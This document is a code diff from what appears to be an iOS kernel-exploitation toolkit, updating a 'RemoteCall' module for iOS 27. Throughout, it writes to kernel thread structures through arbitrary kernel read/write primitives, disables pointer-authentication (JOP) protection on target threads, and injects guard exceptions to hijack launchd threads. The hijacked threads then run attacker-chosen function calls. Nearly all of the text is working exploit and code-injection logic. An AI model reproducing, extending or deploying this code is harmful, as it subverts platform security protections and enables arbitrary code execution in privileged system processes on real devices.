+    uint64_t fp = kread64(kstack + 0x50);
+    uint64_t sp = kread64(kstack + 0x60);
+    if (!is_kaddr_valid(fp) || !is_kaddr_valid(sp) ||
+        fp <= sp || fp >= kstack) return 0;
+
+    const uint64_t wantLr = 0xfffffff00a20938cULL + g_kernel_slide;
+    for (int i = 0; i < 20; i++) {
+        if (!is_kaddr_valid(fp) || fp <= sp || fp >= kstack) return 0;
+        // One 16-byte aligned window gives both saved fp and saved lr on the
+        // normal 16-byte-aligned arm64 frame chain; kreadbuf still splits it
+        // into two windows if the frame pointer is unexpectedly 8-aligned.
+        uint8_t frame[16];
+        memset(frame, 0, sizeof(frame));
+        kreadbuf(fp, frame, sizeof(frame));
+        uint64_t prev = xpaci(*(uint64_t *)frame);
+        uint64_t lr = xpaci(*(uint64_t *)(frame + 8));
+        if (lr == wantLr) {
+            return fp - 0x48;
+        }
+        if (prev == fp) return 0;
+        fp = prev;
+    }
+    return 0;
+}
+
 bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
     // Round 41: fail-closed. A wedged helper is parked in-kernel holding
     // whatever locks it died on (the AMFI/entitlement family) — arming
@@ -2283,6 +2009,15 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
     if (!is_kaddr_valid(currThread)) {
         printf("[%s:%d] invalid target thread %#llx\n",
                __FUNCTION__, __LINE__, currThread);
+        return false;
+    }
+    // iOS 27: platform-task exception replies authenticate pc/lr with a
+    // per-task JOP key userland cannot reproduce. Terminus's 24B156 demo
+    // clears this bit on the target thread before arming; the kernel then
+    // takes the NO_PTRAUTH state conversion path. No-op before iOS 27.
+    if (!thread_disable_user_jop(currThread)) {
+        printf("[RC] iOS 27: could not disable user JOP on thread %#llx — "
+               "refusing to arm\n", currThread);
         return false;
     }
     if (!g_RC_dummyThreadMach || !is_kaddr_valid(g_RC_dummyThreadAddr)) {
@@ -2384,6 +2119,34 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
     if(useMigFilterBypass)
         usleep(100000);
 
+    // iOS 27 / Terminus H12 fast TRO path. Pre-read what does not depend on
+    // the helper being blocked (the target thread's task/thread_ro and the
+    // helper's kernel stack top) while the helper is still suspended, so the
+    // in-kernel window contains only the short frame-chain walk and the slot
+    // write. The legacy 4 KiB page scan remains for every other profile.
+    const bool ios27FastTro = rc_ios27_h12_fast_tro_supported();
+    uint64_t ios27HelperKstack = 0;
+    uint64_t ios27TargetTro = 0;
+    uint64_t ios27TargetTask = 0;
+    if (ios27FastTro) {
+        ios27HelperKstack = thread_get_kstackptr(machThreadAddr);
+        ios27TargetTask = thread_get_task(currThread);
+        ios27TargetTro = thread_get_t_tro(currThread);
+        if (ios27TargetTask != g_RC_taskAddr ||
+            !is_kaddr_valid(ios27TargetTro)) {
+            printf("[RC] iOS 27: fast TRO preflight failed for thread %#llx "
+                   "(task=%#llx want=%#llx tro=%#llx)\n",
+                   currThread, ios27TargetTask, g_RC_taskAddr,
+                   ios27TargetTro);
+            rc_helper_slot_free(helperSlot);
+            pthread_cancel(pthread);
+            mach_port_deallocate(mach_task_self_, machThread);
+            return false;
+        }
+        printf("[RC] iOS 27: fast TRO path helper_kstack=%#llx target_tro=%#llx\n",
+               ios27HelperKstack, ios27TargetTro);
+    }
+
     thread_set_mutex(g_RC_dummyThreadAddr, g_RC_selfThreadCtid);
 
     if (!thread_resume_wrapper(machThread))
@@ -2394,10 +2157,12 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         return false;
     }
 
-    // Poll the helper's kernel stack every 20 ms (was one probe per 200 ms,
-    // which made every SpringBoard arm cost >= 200 ms). Same 2 s budget; a
-    // probe that comes too early just misses and retries, as before. Miss
-    // lines are logged at the old 200 ms cadence so the log doesn't grow.
+    // Poll the helper's kernel stack every 20 ms. On the Terminus iPhone 11
+    // Pro (27.2.1 / 24B156) path the helper's saved thread_ro slot is found
+    // by walking only the lck_mtx_lock frame chain; a 4 KiB page read here
+    // would retarget the 16-byte H12 bulk window 256 times while the helper
+    // is blocked in-kernel holding the AMFI entitlement lock. The old page
+    // scan is kept for iOS 17/18/26, where reads are not ANE model loads.
     for (int i = 0; i < 100; i++)
     {
         usleep(20000);
@@ -2407,11 +2172,71 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         // deadlocked rbd in this window). Bail BEFORE the direct clearing
         // call below adds a second in-kernel exception-ports trap; the
         // candidate arm simply fails and the walk's stop checks abort.
-        if (!t_rc_troswap_teardown &&
-            (remote_call_stop_requested() || excport_gate_blocked())) {
+        if (remote_call_stop_requested() || excport_gate_blocked()) {
             printf("[RC] arm: stop/gate landed mid tro-dance — aborting this "
                    "candidate's arm (no direct clear)\n");
             stopGateLandedInDance = true;
+            break;
+        }
+
+        if (ios27FastTro) {
+            // Only a few probes are useful. The helper enters the syscall and
+            // blocks on the dummy thread mutex immediately; if the frame is
+            // not there after three 20 ms probes, stop paying model loads.
+            if (!is_kaddr_valid(ios27HelperKstack)) {
+                ios27HelperKstack = thread_get_kstackptr(machThreadAddr);
+            }
+            if (!is_kaddr_valid(ios27HelperKstack)) {
+                if (logMiss) printf("[RC] iOS 27: helper kstack unavailable (%#llx)\n",
+                                    ios27HelperKstack);
+                continue;
+            }
+            uint64_t slot = rc_ios27_iphone12_3_tro_slot(ios27HelperKstack);
+            if (!slot) {
+                if (i >= 2) {
+                    printf("[RC] iOS 27: fast TRO frame walk failed after %d "
+                           "probes (helper_kstack=%#llx)\n", i + 1,
+                           ios27HelperKstack);
+                    break;
+                }
+                continue;
+            }
+            if (terminus_backend_is_active()) {
+                // Terminus/H12: the helper's saved TRO slot must go through
+                // the max carrier (or the exact store when the target TRO is
+                // lower), matching the demo's rc_patch_slot.
+                int canary = terminus_backend_kmax64(
+                    slot, g_RC_dummyThreadTro - 1);
+                if (canary != 0) {
+                    printf("[RC] iOS 27: tro-slot canary failed slot=%#llx r=%d\n",
+                           slot, canary);
+                    break;
+                }
+                int wr = 0;
+                if (ios27TargetTro > g_RC_dummyThreadTro) {
+                    wr = terminus_backend_kmax64(slot, ios27TargetTro);
+                } else {
+                    wr = terminus_backend_kwrite64_exact(slot, ios27TargetTro);
+                    if (wr != 0) {
+                        terminus_backend_kmax64(slot, g_RC_dummyThreadTro);
+                    }
+                }
+                if (wr != 0) {
+                    printf("[RC] iOS 27: tro-slot write failed slot=%#llx "
+                           "target=%#llx r=%d\n", slot, ios27TargetTro, wr);
+                    break;
+                }
+                uint64_t nowTro = kread64(slot);
+                if (nowTro != ios27TargetTro) {
+                    printf("[RC] iOS 27: tro-slot verify failed slot=%#llx "
+                           "got=%#llx want=%#llx\n", slot, nowTro,
+                           ios27TargetTro);
+                    break;
+                }
+            } else {
+                kwrite64(slot, ios27TargetTro);
+            }
+            success = true;
             break;
         }
 
@@ -2476,23 +2301,43 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                            __FUNCTION__, __LINE__, tro);
                     continue;
                 }
-                {
-                    uint64_t savedTro = 0;
-                    if (!thread_read64_checked(trunc_page(kernelSP) + found, &savedTro) ||
-                        savedTro != g_RC_dummyThreadTro) {
-                        printf("[RC] arm: tro-slot signature mismatch slot=%#llx "
-                               "got=%#llx want=%#llx — not retargeting\n",
-                               trunc_page(kernelSP) + found, savedTro,
-                               g_RC_dummyThreadTro);
-                        continue;
+                uint64_t slot = trunc_page(kernelSP) + found;
+                if (terminus_backend_is_active()) {
+                    // Terminus/H12: the helper's saved TRO slot must go
+                    // through the max carrier (or the exact store when the
+                    // target TRO is lower), matching the demo's rc_patch_slot.
+                    int canary = terminus_backend_kmax64(
+                        slot, g_RC_dummyThreadTro - 1);
+                    if (canary != 0) {
+                        printf("[RC] iOS 27: tro-slot canary failed "
+                               "slot=%#llx r=%d\n", slot, canary);
+                        break;
                     }
-                }
-                if (!rc_write_tro_slot(trunc_page(kernelSP) + found,
-                                       g_RC_dummyThreadTro, tro)) {
-                    printf("[RC] arm: tro-slot carrier write failed slot=%#llx "
-                           "target=%#llx — continuing to poll\n",
-                           trunc_page(kernelSP) + found, tro);
-                    continue;
+                    int wr = 0;
+                    if (tro > g_RC_dummyThreadTro) {
+                        wr = terminus_backend_kmax64(slot, tro);
+                    } else {
+                        wr = terminus_backend_kwrite64_exact(slot, tro);
+                        if (wr != 0) {
+                            terminus_backend_kmax64(slot,
+                                                    g_RC_dummyThreadTro);
+                        }
+                    }
+                    if (wr != 0) {
+                        printf("[RC] iOS 27: tro-slot write failed "
+                               "slot=%#llx target=%#llx r=%d\n",
+                               slot, tro, wr);
+                        break;
+                    }
+                    uint64_t nowTro = kread64(slot);
+                    if (nowTro != tro) {
+                        printf("[RC] iOS 27: tro-slot verify failed "
+                               "slot=%#llx got=%#llx want=%#llx\n",
+                               slot, nowTro, tro);
+                        break;
+                    }
+                } else {
+                    kwrite64(slot, tro);
                 }
                 success = true;
                 break;
@@ -2522,8 +2367,7 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
     // completed pre-swap; the dummy never runs, so a stale retarget on it can
     // never fire) — skipping it is always safer than entering the trap family
     // in the backgrounding window.
-    if (t_rc_troswap_teardown ||
-        (!remote_call_stop_requested() && !excport_gate_blocked())) {
+    if (!remote_call_stop_requested() && !excport_gate_blocked()) {
         thread_set_exception_ports(g_RC_dummyThreadMach, 0, exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
     } else {
         printf("[RC] arm: stop/gate active — skipping dummy-thread direct clear "
@@ -2615,93 +2459,26 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
     return success;
 }
 
-// Clear the target thread's exception actions through the kernel's own TRO
-// write path (gated TRO swap with port 0; never a direct thread_ro write).
-// Used at destroy for every thread this session retargeted (armed candidates,
-// trojan, synthetic), so a later real fault does not target a dead port.
-static bool rc_clear_thread_exception_actions(uint64_t thread, const char *where)
-{
-    if (!thread || !is_kaddr_valid(thread)) return false;
-    if (!rc_task_write_gate("action-clear")) return false;
-    if (thread_get_task(thread) != g_RC_taskAddr) {
-        printf("[RC] action clear (%s): thread=%#llx not in target — skipped\n",
-               where ?: "?", thread);
-        return false;
-    }
-    if (atomic_load_explicit(&g_rc_helper_wedged_latch, memory_order_acquire)) {
-        printf("[RC] action clear (%s): helper-wedge latch set — refusing new "
-               "TRO swap for thread=%#llx\n", where ?: "?", thread);
-        return false;
-    }
-    if (!g_RC_dummyThreadMach || !is_kaddr_valid(g_RC_dummyThreadAddr)) {
-        printf("[RC] action clear (%s): dummy thread unavailable\n", where ?: "?");
-        return false;
-    }
-    t_rc_troswap_teardown++;
-    bool swapped = set_exception_port_on_thread_gated(MACH_PORT_NULL, thread, false);
-    t_rc_troswap_teardown--;
-    if (!swapped) {
-        printf("[RC] action clear (%s): TRO swap failed thread=%#llx\n",
-               where ?: "?", thread);
-        return false;
-    }
-    uint64_t raw = 0;
-    bool readable = rc_thread_action_port_raw(thread, 12, &raw);
-    bool cleared = readable && native_strip(raw) == 0;
-    printf("[RC] action clear (%s): thread=%#llx ok=%d action12=%#llx\n",
-           where ?: "?", thread, cleared ? 1 : 0,
-           readable ? native_strip(raw) : 0ULL);
-    return cleared;
-}
-
 // Signs pc/lr into *state. Returns false when PAC signing failed (remote_pac
 // returned -1 — e.g. KRW died mid-call): the caller MUST NOT dispatch the
 // thread with this state (a garbage PC inside launchd killed it at 17:50:30,
 // live 10.log → "initproc exited" panic). The safe abort is replying with the
 // thread's UNMODIFIED trapped state, which re-parks it exactly where it was.
-// Cached (no kernel read): did THIS session disable user JOP on `thread`?
-// The JOP save table records every thread we set bit0 on; an entry that is
-// still used means the bit is currently set (restore clears `used` on success).
-static bool rc_thread_user_jop_disabled_cached(uint64_t thread)
-{
-    for (int i = 0; i < g_RC_jopSaveCount && i < RC_JOP_SAVE_MAX; i++) {
-        if (g_RC_jopSaves[i].used && g_RC_jopSaves[i].thread == thread)
-            return true;
-    }
-    return false;
-}
-
 bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
 {
     reap_dead_port_names_if_needed("sign_state");
 
-    // iOS 27 (Fluidity RCDuoRemoteDispatch / xnu arm64 status.c): a thread
-    // whose ARM_MACHINE_THREAD_DISABLE_USER_JOP bit is set (thread+0x100 bit0)
-    // takes the NO_PTRAUTH conversion path. With NO_PTRAUTH set, the kernel
-    // machine_thread_state_set copies pc/lr VERBATIM with no ptrauth handling,
-    // so a PAC-signed pointer would be installed as a literal (corrupt) PC.
-    // Reply raw pointers and keep the NO_PTRAUTH flag; only the legacy
-    // JOP-enabled route below may PAC-sign.
-    bool noPtrauth = (state->__flags & RC_THREAD_FLAG_NO_PTRAUTH) != 0 ||
-                     rc_thread_user_jop_disabled_cached(signingThread);
-    if (noPtrauth) {
-        uint32_t flags = state->__flags;
-        flags &= ~(__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_PC |
-                   __DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_LR |
-                   __DARWIN_ARM_THREAD_STATE64_FLAGS_IB_SIGNED_LR);
-        // The kernel only takes the verbatim passthrough branch when the
-        // reply state carries NO_PTRAUTH (xnu status.c: flags check).
-        flags |= RC_THREAD_FLAG_NO_PTRAUTH;
-        state->__flags = flags;
-        if (pc) state->__pc = native_strip(pc);
-        if (lr) state->__lr = native_strip(lr);
-        static int rawSignLogs = 0;
-        int rawIdx = __atomic_fetch_add(&rawSignLogs, 1, __ATOMIC_RELAXED);
-        if (rawIdx < 4)
-            printf("[RemoteCall] [RC] sign_state: NO_PTRAUTH raw reply thread=%#llx pc=%#llx "
-                   "lr=%#llx flags=%#x\n",
-                   signingThread, state->__pc, state->__lr, state->__flags);
-        return true;
+    // iOS 27: if the target thread has user JOP disabled, the kernel applies
+    // raw pc/lr from the reply without a signature. Clearing __flags mirrors
+    // the Terminus 24B156 RemoteCall example (it replies with flags = 0).
+    if (off_thread_machine_flags && signingThread) {
+        uint32_t jopFlags = kread32(signingThread + off_thread_machine_flags);
+        if (jopFlags & 1u) {
+            if (pc) state->__pc = pc;
+            if (lr) state->__lr = lr;
+            state->__flags = 0;
+            return true;
+        }
     }
 
     if(gIsPACSupported) {
@@ -2778,21 +2555,19 @@ static bool rc_pc_is_sentinel(uint64_t pc)
 }
 
 // Round 19: the exact guard code this session injects (see init: GUARD_TYPE_
-// MACH_PORT / non-fatal flavor / target 0x4141. Terminus demo: a guard code
-// above MAX_OPTIONAL_kGUARD_EXC_CODE (0x00100000) is never fatal even when
-// task_exc_guard has MP_FATAL set, and the unique 0x4141 target marks the
-// message as ours. The kernel delivers our written guard_exc_info_code
-// verbatim as the message's codeFirst, so a received EXC_GUARD is PROVABLY
-// ours iff it matches. This is the responder's ownership gate: it must never
-// mass-answer traps we did not arm.
-#define RC_GUARD_EXC_NON_FATAL   0x00100000ULL
-#define RC_GUARD_TARGET_MARKER   0x4141ULL
+// MACH_PORT / kGUARD_EXC_INVALID_RIGHT / target 0xf503 — the 0xf503 marker is
+// an arbitrary pe_main.js constant no real guard violation carries). The
+// kernel delivers our written guard_exc_info_code verbatim as the message's
+// codeFirst, so a received EXC_GUARD is PROVABLY ours iff it matches. This is
+// the responder's ownership gate: it must never mass-answer traps we did not
+// arm (a real launchd guard violation or another thread's crash answered with
+// its own state resumes the thread into the same fault — the 19:58:34 storm).
 static uint64_t rc_injected_guard_code(void)
 {
     uint64_t code = 0;
     EXC_GUARD_ENCODE_TYPE(code, GUARD_TYPE_MACH_PORT);
-    EXC_GUARD_ENCODE_FLAVOR(code, RC_GUARD_EXC_NON_FATAL);
-    EXC_GUARD_ENCODE_TARGET(code, RC_GUARD_TARGET_MARKER);
+    EXC_GUARD_ENCODE_FLAVOR(code, kGUARD_EXC_INVALID_RIGHT);
+    EXC_GUARD_ENCODE_TARGET(code, 0xf503ULL);
     return code;
 }
 
@@ -2804,7 +2579,7 @@ static bool rc_exc_is_own_guard(const ExceptionMessage *e)
     // variant rewrites the flavor bits on delivery.
     return e->codeFirst == want ||
            ((e->codeFirst >> 61) == GUARD_TYPE_MACH_PORT &&
-            (e->codeFirst & 0xffffffffULL) == RC_GUARD_TARGET_MARKER);
+            (e->codeFirst & 0xffffffffULL) == 0xf503ULL);
 }
 
 // Round 18: generalized crash re-park. Never reply a crash message with its
@@ -2825,8 +2600,6 @@ static void rc_reply_crash_repark(ExceptionMessage *e, uint64_t parkPC,
            (unsigned long long)e->codeFirst, (unsigned long long)e->codeSecond,
            (unsigned long long)e->threadState.__pc,
            (unsigned long long)parkPC, (unsigned long long)parkLR);
-    if (g_RC_callThreadAddr) (void)thread_clear_in_mach_exception(g_RC_callThreadAddr);
-    if (g_RC_trojanThreadAddr) (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
     // No teardown bypass here: this helper also serves LIVE calls (temp-call,
     // call-stable-addr), which must stay refused behind a closed gate (F-04
     // runningboardd ABBA window). Teardown-owned callers enter the per-thread
@@ -2835,11 +2608,11 @@ static void rc_reply_crash_repark(ExceptionMessage *e, uint64_t parkPC,
     // re-traps to our port.
     arm_thread_state64_internal st = e->threadState;
     if (sign_state(g_RC_trojanThreadAddr, &st, parkPC, parkLR)) {
-        rc_reply_session_state(e, &st);
+        rc_reply_with_state(e, &st);
     } else {
         printf("[RC] re-park sign failed (KRW lost?) — replying unmodified; "
                "re-trap returns to our port\n");
-        rc_reply_session_state(e, &e->threadState);
+        rc_reply_with_state(e, &e->threadState);
     }
     g_RC_success = false;
 }
@@ -2862,7 +2635,7 @@ static void rc_temp_stray_or_crash_reply(ExceptionMessage *e, const char *where)
         printf("[RC] temp call (%s): late EXC_GUARD stray on first port — "
                "released with own state; call failed, never dispatched on a "
                "stray\n", where ?: "(unknown)");
-        rc_reply_session_state(e, &e->threadState);
+        rc_reply_with_state(e, &e->threadState);
         g_RC_success = false;
         return;
     }
@@ -2872,6 +2645,7 @@ static void rc_temp_stray_or_crash_reply(ExceptionMessage *e, const char *where)
 
 bool remote_call_current_success(void)
 {
+    if (remote_call_duo_session_active()) return true;
     return g_RC_success;
 }
 
@@ -2882,6 +2656,8 @@ bool remote_call_last_call_ok(void)
 
 int remote_call_current_pid(void)
 {
+    if (remote_call_duo_session_active())
+        return (int)krw_duo_general_session_pid();
     return g_RC_pid;
 }
 
@@ -2956,8 +2732,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     // the process on dead sockets — mid-call that strands this trapped thread).
     // Re-park the thread with its UNMODIFIED trapped state instead.
     if (!kexploit_krw_ready()) {
-        (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-        rc_reply_thread_state(&exc, &exc.threadState, g_RC_trojanThreadAddr);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] KRW LOST before dispatching %s on original thread — thread "
                "re-parked unharmed; call aborted\n", name);
@@ -2977,15 +2752,13 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
         // KRW died mid-call before the PAC sign — dispatching now would send
         // the launchd thread to a garbage PC. Re-park it with its UNMODIFIED
         // trapped state (it re-traps into the port queue, unharmed).
-        (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-        rc_reply_thread_state(&exc, &exc.threadState, g_RC_trojanThreadAddr);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] self-test: call %s aborted on KRW loss BEFORE dispatch — "
                "thread restored=YES (re-parked with trapped state)\n", name);
         return 0;
     }
-    (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-    rc_reply_thread_state(&exc, &exc.threadState, g_RC_trojanThreadAddr);
+    rc_reply_with_state(&exc, &exc.threadState);
 
     if (timeout < 0) {
         printf("[%s:%d] Trojan thread cleanup\n", __FUNCTION__, __LINE__);
@@ -3009,8 +2782,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
         return 0;
     }
     uint64_t retValue = exc2.threadState.__x[0];
-    (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-    rc_reply_thread_state(&exc2, &exc2.threadState, g_RC_trojanThreadAddr);
+    rc_reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, false))
         printf("[%s:%d] %s func's retValue = 0x%llx(%llu)\n", __FUNCTION__, __LINE__, name, retValue, retValue);
     if(strcmp(name, "getpid") == 0 && retValue == 0) {
@@ -3026,6 +2798,22 @@ uint64_t do_remote_call_stable(int timeout, const char *name,
     uint64_t x0, uint64_t x1, uint64_t x2, uint64_t x3,
     uint64_t x4, uint64_t x5, uint64_t x6, uint64_t x7)
 {
+    if (remote_call_duo_session_active()) {
+        uint64_t duoArgs[8] = {x0, x1, x2, x3, x4, x5, x6, x7};
+        uint64_t result = 0;
+        NSError *duoError = nil;
+        __atomic_fetch_add(&g_rc_total_calls, 1, __ATOMIC_RELAXED);
+        BOOL ok = krw_duo_general_call_name(name, duoArgs, &result, &duoError);
+        t_rc_last_call_ok = ok;
+        g_RC_success = ok;
+        if (!ok) {
+            printf("[DUO] call %s failed: %s\n", name ?: "?",
+                   duoError.localizedDescription.UTF8String ?: "unknown");
+            return 0;
+        }
+        (void)timeout;
+        return result;
+    }
     t_rc_last_call_ok = false;
     __atomic_fetch_add(&g_rc_total_calls, 1, __ATOMIC_RELAXED);
     if (!remote_call_kill_args_sane(name, x0, "call-stable")) {
@@ -3072,6 +2860,24 @@ uint64_t do_remote_call_stable_addr(int timeout, uint64_t pcAddr, const char *na
     uint64_t x0, uint64_t x1, uint64_t x2, uint64_t x3,
     uint64_t x4, uint64_t x5, uint64_t x6, uint64_t x7)
 {
+    if (remote_call_duo_session_active()) {
+        uint64_t duoArgs[8] = {x0, x1, x2, x3, x4, x5, x6, x7};
+        uint64_t result = 0;
+        NSError *duoError = nil;
+        __atomic_fetch_add(&g_rc_total_calls, 1, __ATOMIC_RELAXED);
+        BOOL ok = krw_duo_general_call_address(pcAddr, duoArgs, &result,
+                                               &duoError);
+        t_rc_last_call_ok = ok;
+        g_RC_success = ok;
+        if (!ok) {
+            printf("[DUO] call-addr %s 0x%llx failed: %s\n", name ?: "?",
+                   (unsigned long long)pcAddr,
+                   duoError.localizedDescription.UTF8String ?: "unknown");
+            return 0;
+        }
+        (void)timeout;
+        return result;
+    }
     // Round 22-regression: the addr path must not bypass the kill() hard-stop.
     t_rc_last_call_ok = false;
     __atomic_fetch_add(&g_rc_total_calls, 1, __ATOMIC_RELAXED);
@@ -3141,8 +2947,7 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     // sockets; dispatching without them either exit(0)s the process mid-call
     // or sends the launchd thread to a garbage PC. Re-park unharmed instead.
     if (!kexploit_krw_ready()) {
-        (void)thread_clear_in_mach_exception(g_RC_callThreadAddr);
-        rc_reply_thread_state(&exc, &exc.threadState, g_RC_callThreadAddr);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] KRW LOST before dispatching %s on synthetic thread — thread "
                "re-parked unharmed; call aborted\n", name ?: "(addr-call)");
@@ -3163,16 +2968,14 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         // case (live 10.log): a background detach slipped in and the thread was
         // dispatched with PC=-1, killing launchd 25 s later. NEVER dispatch on
         // a failed sign: re-park the thread with its UNMODIFIED trapped state.
-        (void)thread_clear_in_mach_exception(g_RC_callThreadAddr);
-        rc_reply_thread_state(&exc, &exc.threadState, g_RC_callThreadAddr);
+        rc_reply_with_state(&exc, &exc.threadState);
         g_RC_success = false;
         printf("[RC] self-test: call %s aborted on KRW loss BEFORE dispatch — "
                "thread restored=YES (re-parked with trapped state)\n",
                name ?: "(addr-call)");
         return 0;
     }
-    (void)thread_clear_in_mach_exception(g_RC_callThreadAddr);
-    rc_reply_thread_state(&exc, &exc.threadState, g_RC_callThreadAddr);
+    rc_reply_with_state(&exc, &exc.threadState);
 
     if (timeout < 0) {
         printf("[%s:%d] Trojan thread cleanup\n", __FUNCTION__, __LINE__);
@@ -3235,8 +3038,7 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
         return 0;
     }
     uint64_t retValue = exc2.threadState.__x[0];
-    (void)thread_clear_in_mach_exception(g_RC_callThreadAddr);
-    rc_reply_thread_state(&exc2, &exc2.threadState, g_RC_callThreadAddr);
+    rc_reply_with_state(&exc2, &exc2.threadState);
     if (remote_call_should_log_result(name, true))
         printf("[%s:%d] %s func's retValue = 0x%llx(%llu)\n", __FUNCTION__, __LINE__, name ?: "(addr-call)", retValue, retValue);
     t_rc_last_call_ok = true;
@@ -3285,7 +3087,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
                        "is itself a park state (cross-session theft, 071602); "
                        "restoring would re-park it forever\n",
                        (unsigned long long)state->__pc);
-                rc_reply_session_state(&exc, &exc.threadState);
+                rc_reply_with_state(&exc, &exc.threadState);
                 return false;
             }
             state->__flags = exc.threadState.__flags;
@@ -3298,8 +3100,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
                 printf("[RC] thread restore: re-sign failed — replying RAW original "
                        "state (kernel-trap signed)\n");
             }
-            (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-            rc_reply_session_state(&exc, state);
+            rc_reply_with_state(&exc, state);
             printf("[RC] thread restore: trojan thread resumed with original state\n");
             return true;
         }
@@ -3310,7 +3111,7 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
             printf("[RC] thread restore: late EXC_GUARD stray released with own "
                    "state while awaiting the trojan's park trap (attempt %d)\n",
                    attempt + 1);
-            rc_reply_session_state(&exc, &exc.threadState);
+            rc_reply_with_state(&exc, &exc.threadState);
             continue;
         }
         // The trojan (or another injected thread) CRASHED instead of parking:
@@ -3333,86 +3134,6 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
 // "initproc exited" ~22 s later. Runs before port destruction in BOTH destroy
 // and abandon so teardown leaves zero trapped threads behind, and the count is
 // logged as the guard-injection symmetry check.
-// iOS 27 (lara-f2 REMOTECALL.md §1): pick a candidate deterministically
-// instead of waiting for an idle launchd thread to hit a guarded port on its
-// own. Priority: a RUNNABLE thread that is its CPU's active_thread (the guard
-// AST + cpu pending_ast trap is taken on its next return to user mode), then
-// any runnable thread, then the first non-stopped/waiting thread. Thread state
-// word is thread+0x1f0 (low 32 bits); CPU link thread+0x1b8, cpu+0x30 == thread.
-static uint64_t rc_pick_preferred_target_thread(uint64_t task, int *outClass)
-{
-    if (outClass) *outClass = 0;
-    uint64_t first = 0;
-    if (!thread_read64_checked(task + off_task_threads_next, &first) ||
-        !is_kaddr_valid(first)) return 0;
-    uint64_t activeCands[8], runCands[8], waitCands[4];
-    int activeN = 0, runN = 0, waitN = 0;
-    int stateDiag = 0;
-    uint64_t scan = first;
-    for (int i = 0; i < 64 && is_kaddr_valid(scan); i++) {
-        uint64_t tro = thread_get_t_tro(scan);
-        if (is_kaddr_valid(tro)) {
-            uint64_t ttask = 0;
-            if (thread_read64_checked(tro + off_thread_ro_tro_task, &ttask) &&
-                ttask == task) {
-                uint64_t stateQ = 0;
-                bool stateOk = thread_read64_checked(scan + 0x1f0ULL, &stateQ);
-                uint32_t tstate = (uint32_t)stateQ;
-                uint64_t kstack = 0;
-                bool kstackOk = off_thread_machine_kstackptr &&
-                    thread_read64_checked(scan + off_thread_machine_kstackptr, &kstack);
-                if (kstackOk && kstack == 0 && i < 2) {
-                    for (int r = 0; r < 4; r++) {
-                        usleep(1000);
-                        kstackOk = off_thread_machine_kstackptr &&
-                            thread_read64_checked(scan + off_thread_machine_kstackptr, &kstack);
-                        if (!kstackOk || kstack != 0) break;
-                    }
-                }
-                uint64_t cpu = 0, active = 0;
-                if (thread_read64_checked(scan + 0x1b8ULL, &cpu) && is_kaddr_valid(cpu))
-                    (void)thread_read64_checked(cpu + 0x30ULL, &active);
-                bool kstackValid = kstackOk && is_kaddr_valid(kstack);
-                bool stateRunnable = stateOk && (tstate & 0x04) &&
-                    !(tstate & (0x01 | 0x02 | 0x08 | 0x10 | 0x20 | 0x80));
-                if (kstackValid) {
-                    // A thread that is its CPU's active_thread is runnable by
-                    // definition — accept it even if the state word offset is
-                    // not calibrated for this build.
-                    if (active == scan && activeN < 8) {
-                        activeCands[activeN++] = scan;
-                    } else if (stateRunnable && runN < 8) {
-                        runCands[runN++] = scan;
-                    } else if (waitN < 4) {
-                        // Any remaining valid thread is a fallback candidate;
-                        // keep the first few. (The old i==0 + state-bit gate
-                        // depended on the 24A435 state offset 0x1f0, which is
-                        // uncalibrated on 24B5089g and rejected EVERY thread.)
-                        waitCands[waitN++] = scan;
-                    }
-                    if (stateDiag < 3) {
-                        stateDiag++;
-                        printf("[RemoteCall] pick diag thread=%#llx state1f0=%#x "
-                               "cpu=%#llx active=%#llx kstack=%#llx tro_ok=1\n",
-                               scan, tstate, cpu, active, kstack);
-                    }
-                }
-            }
-        }
-        uint64_t next = 0;
-        if (!thread_read64_checked(scan + off_thread_task_threads_next, &next)) break;
-        if (!is_kaddr_valid(next) || next == scan || next == task + off_task_threads_next) break;
-        scan = next;
-    }
-    uint64_t target = activeN ? activeCands[0]
-                   : (runN ? runCands[0] : (waitN ? waitCands[0] : 0));
-    if (outClass) *outClass = activeN ? 1 : (runN ? 2 : (waitN ? 3 : 0));
-    printf("[RemoteCall] [RC] pick target: %#llx (class=%s activeN=%d runN=%d waitN=%d)\n",
-           target, activeN ? "cpu-active" : (runN ? "runnable" : (waitN ? "waiting" : "none")),
-           activeN, runN, waitN);
-    return target;
-}
-
 // Round 8: validate an injection-walk candidate IMMEDIATELY before any write
